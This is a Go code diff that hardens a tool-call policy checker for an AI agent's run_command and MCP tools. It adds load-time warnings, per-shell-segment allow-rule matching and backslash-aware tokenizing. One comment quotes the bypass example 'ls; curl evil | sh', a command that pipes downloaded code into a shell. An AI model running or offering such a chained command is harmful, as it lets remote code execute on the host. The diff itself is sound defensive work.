@@ -2,34 +2,83 @@ package tool
 
 import (
 	"encoding/json"
+	"fmt"
+	"io"
+	"os"
 	"regexp"
 	"strings"
 
 	"github.com/peterwwillis/zop/internal/config"
 )
 
+// WarningWriter receives policy diagnostics emitted once at load time.
+// Tests can replace it to capture or discard warnings.
+var WarningWriter io.Writer = os.Stderr
+
 // PolicyChecker handles tool call validation against a policy.
 type PolicyChecker struct {
-	policy  config.ToolPolicy
-	regexps map[string]*regexp.Regexp // compiled pattern cache
+	policy   config.ToolPolicy
+	regexps  map[string]*regexp.Regexp // compiled pattern cache
+	warnings []string                  // load-time diagnostics
 }
 
 // NewPolicyChecker creates a new PolicyChecker, precompiling every regex in
 // the policy. An invalid pattern is reported here instead of silently making
-// a rule inert at match time.
+// a rule inert at match time. Configuration mistakes that would otherwise be
+// silent (for example an allow entry with no tool field) are reported once,
+// here, rather than on every tool call.
 func NewPolicyChecker(policy config.ToolPolicy) (*PolicyChecker, error) {
 	pc := &PolicyChecker{policy: policy, regexps: make(map[string]*regexp.Regexp)}
-	for _, entry := range append(append([]config.ToolEntry{}, policy.DenyList...), policy.AllowList...) {
-		if err := pc.compile(entry.Regex); err != nil {
-			return nil, err
-		}
-		for _, pattern := range entry.RegexArray {
-			if err := pc.compile(pattern); err != nil {
+	for _, list := range [][]config.ToolEntry{policy.DenyList, policy.AllowList} {
+		for _, entry := range list {
+			if err := pc.compileEntry(entry); err != nil {
 				return nil, err
 			}
 		}
 	}
+	pc.checkEntries()
 	return pc, nil
+}
+
+func (pc *PolicyChecker) compileEntry(entry config.ToolEntry) error {
+	if err := pc.compile(entry.Regex); err != nil {
+		return err
+	}
+	for _, pattern := range entry.RegexArray {
+		if err := pc.compile(pattern); err != nil {
+			return err
+		}
+	}
+	return nil
+}
+
+// Warnings returns the diagnostics produced when the policy was loaded.
+func (pc *PolicyChecker) Warnings() []string {
+	out := make([]string, len(pc.warnings))
+	copy(out, pc.warnings)
+	return out
+}
+
+func (pc *PolicyChecker) warnf(format string, args ...any) {
+	msg := fmt.Sprintf(format, args...)
+	pc.warnings = append(pc.warnings, msg)
+	fmt.Fprintf(WarningWriter, "Warning: tool policy: %s\n", msg)
+}
+
+// checkEntries reports allow entries that rely on the implicit run_command
+// default. Such an entry can never grant an MCP tool (which must be named
+// explicitly), so the MCP tool stays denied with no other hint.
+func (pc *PolicyChecker) checkEntries() {
+	for i, entry := range pc.policy.AllowList {
+		if entry.Tool != "" {
+			continue
+		}
+		msg := fmt.Sprintf("allow_list[%d] has no \"tool\" field and is treated as run_command; name MCP tools explicitly", i)
+		if len(entry.Exact) == 0 && entry.Regex == "" && len(entry.RegexArray) == 0 {
+			msg += " (it has no filters either, so it allows every run_command invocation)"
+		}
+		pc.warnf("%s", msg)
+	}
 }
 
 func (pc *PolicyChecker) compile(pattern string) error {
@@ -73,23 +122,23 @@ func (pc *PolicyChecker) IsAllowed(toolName string, args string) bool {
 		}
 	}
 
-	// 2. Check for DenyTags
+	// 2. Check the allow list together with the tag filters. A matching entry
+	// that carries a denied tag never grants access, but it must not stop the
+	// scan: a later entry without denied tags can still grant the same call,
+	// so the decision is made after every entry has been considered.
 	allowed := false
 	for _, entry := range pc.policy.AllowList {
-		if pc.matchesAllow(entry, toolName, args) {
-			// If it matches an allow entry, we still check if it has a denied tag
-			if pc.hasDeniedTag(entry.Tags) {
-				return false
-			}
-			// If it matches and we have AllowTags, check if it has at least one allow tag
-			if len(pc.policy.AllowTags) > 0 {
-				if pc.hasAllowedTag(entry.Tags) {
-					allowed = true
-				}
-			} else {
-				allowed = true
-			}
+		if !pc.matchesAllow(entry, toolName, args) {
+			continue
 		}
+		if pc.hasDeniedTag(entry.Tags) {
+			continue
+		}
+		// When AllowTags is set, an entry needs at least one allow tag.
+		if len(pc.policy.AllowTags) > 0 && !pc.hasAllowedTag(entry.Tags) {
+			continue
+		}
+		allowed = true
 	}
 
 	return allowed
@@ -167,19 +216,33 @@ func (pc *PolicyChecker) matches(entry config.ToolEntry, toolName string, args s
 	return false
 }
 
-// matchesAllow applies allow-list matching. For run_command the pattern is
-// matched against the raw command only, preserving user-facing allow-rule
-// semantics; for other tools (MCP) it is matched against the raw JSON args.
+// matchesAllow applies allow-list matching. For run_command a regex rule must
+// match every shell segment of the command, not just the raw text, so an
+// anchored rule such as ^ls cannot be stretched into "ls; curl evil | sh" by
+// appending a command tail. Segments are the same units matchesDeny inspects.
+// For other tools (MCP) the rule is matched against the raw JSON args.
 func (pc *PolicyChecker) matchesAllow(entry config.ToolEntry, toolName string, args string) bool {
 	return pc.matches(entry, toolName, args, func(command string, _ []string, rawArgs string) bool {
 		re := pc.lookup(entry.Regex)
 		if re == nil {
 			return false
 		}
-		if toolName == "run_command" {
-			return re.MatchString(command)
+		if toolName != "run_command" {
+			return re.MatchString(rawArgs)
 		}
-		return re.MatchString(rawArgs)
+		// A rule must cover the whole command line: every segment has to be
+		// allowed on its own. A command with no recognisable segment (empty
+		// string) fails closed.
+		segments := splitShellSegments(command)
+		if len(segments) == 0 {
+			return false
+		}
+		for _, segment := range segments {
+			if !re.MatchString(segment) {
+				return false
+			}
+		}
+		return true
 	})
 }
 
@@ -255,7 +318,9 @@ func (pc *PolicyChecker) hasAllowedTag(tags []string) bool {
 	return false
 }
 
-// detokenize handles simple shell-like splitting (quotes, spaces).
+// detokenize handles simple shell-like splitting (quotes, spaces, and
+// backslash escapes). An escaped quote is data, not a delimiter: `echo \"hi\"`
+// tokenizes to [echo, "hi"] (quotes kept as literal characters).
 func (pc *PolicyChecker) detokenize(s string) []string {
 	var parts []string
 	var current strings.Builder
@@ -266,6 +331,17 @@ func (pc *PolicyChecker) detokenize(s string) []string {
 	for i := 0; i < len(runes); i++ {
 		r := runes[i]
 		switch {
+		case !inQuote && r == '\\' && i+1 < len(runes):
+			// Outside quotes a backslash escapes the next character.
+			i++
+			current.WriteRune(runes[i])
+		case inQuote && quoteChar == '"' && r == '\\' && i+1 < len(runes):
+			// Inside double quotes a backslash also escapes the next character.
+			i++
+			current.WriteRune(runes[i])
+		case !inQuote && r == '\\':
+			// Trailing backslash with nothing to escape: keep it literally.
+			current.WriteRune(r)
 		case (r == '"' || r == '\'') && !inQuote:
 			inQuote = true
 			quoteChar = r
